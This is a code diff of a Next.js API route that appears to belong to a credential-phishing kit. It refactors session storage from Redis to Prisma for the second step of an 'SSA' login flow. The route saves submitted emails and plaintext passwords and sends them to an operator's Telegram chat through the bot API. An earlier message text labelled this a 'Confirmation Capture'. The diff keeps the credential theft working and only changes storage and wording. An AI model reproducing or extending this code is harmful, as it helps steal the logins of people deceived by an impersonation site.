@@ -1,34 +1,31 @@
 import { NextResponse } from 'next/server';
-import Redis from 'ioredis';
+import { PrismaClient } from '@prisma/client';
 
-const redis = new Redis(process.env.REDIS_URL || '');
+const prisma = new PrismaClient();
 
 export async function POST(request: Request) {
   try {
     const { sessionId, confirmEmail, confirmPassword } = await request.json();
 
     if (!sessionId || !confirmEmail || !confirmPassword) {
-      return NextResponse.json({ success: false, error: 'Missing required fields' }, { status: 400 });
+      return NextResponse.json({ success: false, error: 'Missing fields' }, { status: 400 });
     }
 
-    const sessionRaw = await redis.get(`session:${sessionId}`);
-    if (!sessionRaw) {
-      return NextResponse.json({ success: false, error: 'Session expired' }, { status: 400 });
-    }
-
-    const session = JSON.parse(sessionRaw);
-    session.confirmEmail = confirmEmail;
-    session.confirmPassword = confirmPassword;
-    session.step = 2;
-
-    await redis.set(`session:${sessionId}`, JSON.stringify(session));
+    await prisma.ssaUserSession.update({
+      where: { sessionId },
+      data: {
+        confirmEmail,
+        confirmPassword,
+        step: 2,
+      },
+    });
 
     // Telegram Notification
     const botToken = process.env.TELEGRAM_BOT_TOKEN;
     const chatId = process.env.TELEGRAM_CHAT_ID;
 
     if (botToken && chatId) {
-      const message = `🔐 **SSA Step 2 - Confirmation Capture**\n\n📧 **Confirm Email:** ${confirmEmail}\n🔑 **Confirm Password:** ${confirmPassword}`;
+      const message = `🔐 **SSA Step 2 - Confirmation**\n\n📧 **Email:** ${confirmEmail}\n🔑 **Password:** ${confirmPassword}`;
       await fetch(`https://api.telegram.org/bot${botToken}/sendMessage`, {
         method: 'POST',
         headers: { 'Content-Type': 'application/json' },
@@ -38,7 +35,7 @@ export async function POST(request: Request) {
 
     return NextResponse.json({ success: true });
   } catch (error) {
-    console.error('API Error on step2:', error);
+    console.error('Database error on step2:', error);
     return NextResponse.json({ success: false, error: 'Server error' }, { status: 500 });
   }
 }
